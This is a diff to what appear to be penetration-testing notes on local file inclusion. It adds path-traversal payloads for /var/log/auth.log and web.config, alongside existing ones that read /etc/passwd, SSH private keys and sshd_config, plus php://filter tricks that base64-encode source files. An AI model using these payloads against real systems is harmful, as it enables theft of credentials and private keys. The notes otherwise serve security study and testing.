@@ -218,12 +218,18 @@ web.config file could execute code. Let’s craft a web.config file with the sam
 try:   
 ```
 ../../../../../../../../../etc/passwd
+/var/log/auth.log
 ../../../../var/log/apache2/access.log
 ../../home/<user>/.ssh/id_rsa
 ../../home/<user>/.ssh/id_ecdsa 
 
 # check ssh config
 ../../../etc/ssh/sshd_config
+
+../../../../../../inetpub/wwwroot/web.config
+
+```
+
 ```
 
 e.g.
@@ -263,10 +269,7 @@ http://localhost/include.php?page=php://filter/resource=/etc/passwd
 php://filter/convert.base64-encode/resource=index
 php://filter/convert.base64-encode/resource=index.php
 ```
-- LFI example
-```
-../../../../../../inetpub/wwwroot/web.config
-```
+
  - cron job on web page
 -  SQL injection 
  
